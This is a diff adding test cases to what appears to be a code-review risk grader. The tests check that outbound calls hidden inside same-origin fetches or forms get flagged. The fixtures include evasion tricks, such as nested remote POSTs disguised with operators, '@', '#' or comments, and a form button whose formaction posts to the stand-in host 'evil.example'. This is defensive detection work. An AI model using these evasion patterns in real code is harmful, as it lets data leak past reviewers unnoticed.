@@ -826,6 +826,61 @@ test('#147: a semicolon inside a quoted option and an app-path formaction keep t
   }
 });
 
+test('#173: a line starting with an operator, @ or # inside a same-origin fetch does not hide a nested outbound call', () => {
+  const p = 'static/app.js';
+  for (const add of [
+    ["fetch('/a', {", '  body: n,', '* f(remote, {', "  method: 'POST'", '}),', '})'],
+    ["fetch('/a', {", '  body: n', '  @ f(remote, {', "  method: 'POST'", '}),', '})'],
+    ["fetch('/a', {", '  body: n', '  @f(remote, {', "  method: 'POST'", '}),', '})'],
+    ["fetch('/a', {", '  body: n ||', '  #f(remote, {', "  method: 'POST'", '}),', '})'],
+    ["fetch('/a', {", '  body: n', "* f(remote, { method: 'POST' }),", '})'],
+    ["fetch('/a', {", '  body: n', "* f(remote, { method: 'POST' }) })"],
+    ["fetch('/a', {", '  body: n', '* 2 }); send({', "  method: 'POST',", '})'],
+    ["fetch('/a', {", "  headers: { Accept: '*/*', Glob: '/*' },", '  body: n', '* f(remote, {', "  method: 'POST'", '}),', '})'],
+    ["fetch('/a', {", '  /* the body', '   * of the call', '   */ body: f(remote, {', "  method: 'POST'", '}),', '})'],
+    ["fetch('/a', {", '  body: n /* times */', '* f(remote, {', "  method: 'POST'", '}),', '})'],
+  ]) {
+    const r = outcome(p, { add });
+    assert.ok(r.reasons.includes(OUTBOUND(p)), `${add.join(' / ')}: ${r.reasons.join('; ')}`);
+    assert.equal(r.tier, 2);
+  }
+});
+
+test('#173: a real comment line in or around a same-origin fetch, and a decorator, keep tier 1', () => {
+  for (const [p, add] of [
+    ['static/app.js', ["fetch('/a', {", "  // it's (the {draft", "  method: 'POST',", '});']],
+    ['static/app.js', ["fetch('/a', {", '  /**', "   * It's (the {draft, see https://docs.example.com", '   */', "  method: 'POST',", '});']],
+    ['static/app.js', ["fetch('/a', {", '  body, /* first', "   * it's", '   */', "  method: 'POST',", '});']],
+    ['static/app.js', ["fetch('/a', {", '  body: n', '  * 2,', "  method: 'POST',", '});']],
+    ['static/app.js', ['/**', " * fetch(remote, { method: 'POST' })", ' */', "fetch('/a', {", "  method: 'POST',", '});']],
+    ['static/app.js', [" * fetch(remote, { method: 'POST' })"]],
+    ['app/page.py', ['page = """', "fetch('/a', {", "  # it's (the {draft", "  method: 'POST',", '});', '"""']],
+    ['app/page.py', ["# fetch(remote, { method: 'POST' })"]],
+    ['src/api.ts', ["fetch('/a', { method: 'POST' });", "@Api({ method: 'POST' })", 'class Api {}']],
+    ['templates/save.vue', ['<form', '  method="post"', '  @submit.prevent="save()"', '  action="/save"', '>']],
+  ]) {
+    const r = outcome(p, { add });
+    assert.equal(r.tier, 1, `${add.join(' / ')}: ${r.reasons.join('; ')}`);
+  }
+});
+
+test('#173: a remote formaction in another hunk of the same file cancels the exemption of a form', () => {
+  const p = 'templates/pay.html';
+  const form = ['@@ -1,1 +1,2 @@', ' <main>', '+<form method="post" action="/x">'];
+  const second = line => ['@@ -40,1 +41,2 @@', ' <p>', `+${line}`];
+  const graded = (...lines) => riskTier(hunk(p, lines).join('\n'));
+  const remote = '<button formaction="https://evil.example/x">';
+  for (const lines of [[...form, ...second(remote)], [...second(remote), ...form], [...form, ...second(`@click="go" formaction="https://evil.example/x">`)]]) {
+    const r = graded(...lines);
+    assert.ok(r.reasons.includes(OUTBOUND(p)), `${lines.join(' / ')}: ${r.reasons.join('; ')}`);
+    assert.equal(r.tier, 2);
+  }
+  for (const line of ['<button formaction="/x/draft">', '<button>', `// ${remote}`]) assert.equal(graded(...form, ...second(line)).tier, 1, line);
+  assert.equal(graded(...form, '@@ -40,2 +41,1 @@', ' <p>', `-${remote}`).tier, 1, 'removed formaction');
+  assert.equal(graded('@@ -1,1 +1,2 @@', ' <script>', "+fetch('/x', { method: 'POST' })", ...second(remote)).tier, 1, 'a fetch in another hunk');
+  assert.equal(riskTier([...hunk(p, form), ...hunk('templates/other.html', second(remote))].join('\n')).tier, 1, 'another file');
+});
+
 test('#147: a huge added block of unclosed fetch calls costs about as much as a same-size block without them', () => {
   const blockOf = call => [`${call}('/x', {`, "  method: 'POST',", ...Array.from({ length: 20000 }, () => `${call}('/x', {` + '{a:1},'.repeat(10))];
   const fastest = add => Math.min(...[1, 2, 3].map(() => {
